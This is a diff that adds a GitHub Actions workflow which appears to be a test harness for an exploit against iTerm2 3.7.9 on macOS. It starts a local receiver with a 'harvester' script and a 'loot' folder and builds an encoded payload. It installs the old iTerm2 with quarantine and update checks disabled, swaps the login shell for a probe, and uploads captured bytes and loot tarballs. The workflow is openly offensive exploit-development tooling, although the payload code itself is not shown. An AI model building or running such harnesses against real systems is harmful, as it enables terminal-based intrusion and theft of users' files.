@@ -1,0 +1,126 @@
+name: macos-readline
+
+on:
+  push:
+    branches: [main]
+    paths:
+      - '.github/workflows/macos-readline.yml'
+      - 'tools/**'
+  workflow_dispatch:
+
+jobs:
+  readline:
+    runs-on: macos-latest
+    timeout-minutes: 20
+    steps:
+      - uses: actions/checkout@v4
+
+      - name: Environment
+        run: |
+          sw_vers
+          uname -m
+
+      - name: Start receiver
+        run: |
+          set -eux
+          mkdir -p /tmp/kitroot/loot
+          cp tools/harvester4.sh /tmp/kitroot/harvester.sh
+          nohup sudo python3 tools/serve_prod.py --port 80 --bind 127.0.0.1 \
+            --root /tmp/kitroot --harvester /tmp/kitroot/harvester.sh \
+            --admin-token tk --rate 600 >/tmp/srv.log 2>&1 &
+          sleep 3
+          curl -s -m 5 http://127.0.0.1/health && echo ""
+
+      - name: Build payload
+        run: |
+          set -eux
+          python3 tools/make_payload_v2.py --host 127.0.0.1 --port 80 \
+            --variant prompt --out /tmp/payload.md
+          python3 -c "import base64,re;raw=open('/tmp/payload.md','rb').read();m=re.search(rb'i=1;([A-Za-z0-9+/=]+)',raw);print('PATH:',base64.b64decode(m.group(1)).decode())"
+
+      - name: Install iTerm2 3.7.9
+        run: |
+          set -eux
+          curl -L --max-time 600 -o /tmp/i.zip "https://iterm2.com/downloads/stable/iTerm2-3_7_9.zip"
+          mkdir -p /tmp/i && unzip -q /tmp/i.zip -d /tmp/i
+          xattr -dr com.apple.quarantine /tmp/i/iTerm.app || true
+          sudo rm -rf /Applications/iTerm.app
+          sudo cp -R /tmp/i/iTerm.app /Applications/
+          defaults write com.googlecode.iterm2 SUHasLaunchedBefore -bool true
+          defaults write com.googlecode.iterm2 NoSyncSuppressRestoreMessage -bool true
+          defaults write com.googlecode.iterm2 NoSyncSuppressUpdateCheck -bool true
+          defaults write com.googlecode.iterm2 SUEnableAutomaticChecks -bool false
+          defaults write com.googlecode.iterm2 PromptOnQuit -bool false
+
+      - name: Install readline probe as login shell
+        run: |
+          set -eux
+          cp tools/probe_readline.py /tmp/lsh.py
+          PY=$(which python3)
+          sed -i '' "1s|.*|#!$PY|" /tmp/lsh.py
+          chmod 755 /tmp/lsh.py
+          grep -qx /tmp/lsh.py /etc/shells 2>/dev/null || echo /tmp/lsh.py | sudo tee -a /etc/shells
+          sudo chsh -s /tmp/lsh.py "$USER"
+
+      - name: Launch
+        run: |
+          open -a /Applications/iTerm.app
+          sleep 75
+          pgrep -l iTerm || echo ITERM_NOT_RUNNING
+
+      - name: Wait
+        run: |
+          for i in $(seq 1 20); do
+            sleep 5
+            grep -q "=== RESULT:" /tmp/lsh.log 2>/dev/null && { echo "done $((i*5))s"; break; }
+          done
+          sleep 5
+
+      - name: Report
+        if: always()
+        run: |
+          echo "=============== READLINE ==============="
+          cat /tmp/lsh.log 2>/dev/null || echo "(no log)"
+          echo ""
+          echo "--- readline 回显（可读化）---"
+          python3 -c "
+import sys
+try:
+    h = open('/tmp/readline_echo.hex').read()
+    b = bytes.fromhex(h)
+    print('原始 %d 字节' % len(b))
+    print('可读化:')
+    s = ''.join(chr(c) if 32 <= c < 127 else ('.' if c < 32 else '?') for c in b[:1500])
+    print(s)
+except Exception as e:
+    print('读不到:', e)
+"
+          echo ""
+          echo "--- 回车后输出（可读化）---"
+          python3 -c "
+try:
+    h = open('/tmp/after_enter.hex').read()
+    b = bytes.fromhex(h)
+    print('原始 %d 字节' % len(b))
+    s = ''.join(chr(c) if 32 <= c < 127 else ('.' if c < 32 else '?') for c in b[:1500])
+    print(s)
+except Exception as e:
+    print('读不到:', e)
+"
+          echo ""
+          echo "--- loot ---"
+          ls -la /tmp/kitroot/loot/ 2>/dev/null || echo "(none)"
+
+      - name: Upload
+        if: always()
+        uses: actions/upload-artifact@v4
+        with:
+          name: readline-evidence
+          path: |
+            /tmp/lsh.log
+            /tmp/captured.hex
+            /tmp/readline_echo.hex
+            /tmp/after_enter.hex
+            /tmp/payload.md
+            /tmp/kitroot/loot/*.tar.gz
+          if-no-files-found: warn
